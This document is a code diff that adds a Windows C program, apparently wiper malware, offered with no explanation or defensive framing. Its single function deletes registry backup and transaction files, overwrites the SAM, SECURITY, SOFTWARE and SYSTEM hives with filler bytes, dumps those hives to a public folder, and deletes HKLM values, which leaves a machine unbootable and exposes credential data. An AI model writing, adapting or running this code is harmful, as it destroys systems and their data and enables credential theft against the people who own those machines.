@@ -1,0 +1,39 @@
+#include <windows.h>
+DWORD WINAPI RegistryBackupKiller(LPVOID lpParam){
+    system("del /f /q /s C:\\Windows\\System32\\config\\RegBack\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\config\\*.sav > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\config\\*.log > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\config\\*.jrs > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\config\\*.blf > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\config\\*.regtrans-ms > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\config\\*.TM.blf > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\config\\*.TMContainer* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\config\\TxR\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\config\\systemprofile\\*.* > nul 2>&1");
+    HANDLE hSam = CreateFileA("C:\\Windows\\System32\\config\\SAM",GENERIC_WRITE,FILE_SHARE_READ,NULL,OPEN_EXISTING,0,NULL);
+    if(hSam!=INVALID_HANDLE_VALUE){
+        BYTE* b=(BYTE*)VirtualAlloc(NULL,1048576,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        if(b){memset(b,0xFF,1048576);DWORD w;WriteFile(hSam,b,1048576,&w,NULL);VirtualFree(b,0,MEM_RELEASE);}
+        CloseHandle(hSam);}
+    HANDLE hSec = CreateFileA("C:\\Windows\\System32\\config\\SECURITY",GENERIC_WRITE,FILE_SHARE_READ,NULL,OPEN_EXISTING,0,NULL);
+    if(hSec!=INVALID_HANDLE_VALUE){
+        BYTE* b=(BYTE*)VirtualAlloc(NULL,1048576,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        if(b){memset(b,0xDE,1048576);DWORD w;WriteFile(hSec,b,1048576,&w,NULL);VirtualFree(b,0,MEM_RELEASE);}
+        CloseHandle(hSec);}
+    HANDLE hSoft = CreateFileA("C:\\Windows\\System32\\config\\SOFTWARE",GENERIC_WRITE,FILE_SHARE_READ,NULL,OPEN_EXISTING,0,NULL);
+    if(hSoft!=INVALID_HANDLE_VALUE){
+        BYTE* b=(BYTE*)VirtualAlloc(NULL,104857600,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        if(b){memset(b,0xAA,104857600);DWORD w;WriteFile(hSoft,b,104857600,&w,NULL);VirtualFree(b,0,MEM_RELEASE);}
+        CloseHandle(hSoft);}
+    HANDLE hSysm = CreateFileA("C:\\Windows\\System32\\config\\SYSTEM",GENERIC_WRITE,FILE_SHARE_READ,NULL,OPEN_EXISTING,0,NULL);
+    if(hSysm!=INVALID_HANDLE_VALUE){
+        BYTE* b=(BYTE*)VirtualAlloc(NULL,104857600,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        if(b){memset(b,0xCC,104857600);DWORD w;WriteFile(hSysm,b,104857600,&w,NULL);VirtualFree(b,0,MEM_RELEASE);}
+        CloseHandle(hSysm);}
+    system("reg save HKLM\\SAM C:\\Users\\Public\\sam.save > nul 2>&1");
+    system("reg save HKLM\\SYSTEM C:\\Users\\Public\\sys.save > nul 2>&1");
+    system("reg save HKLM\\SOFTWARE C:\\Users\\Public\\soft.save > nul 2>&1");
+    system("reg save HKLM\\SECURITY C:\\Users\\Public\\sec.save > nul 2>&1");
+    system("reg delete HKLM /va /f > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,RegistryBackupKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
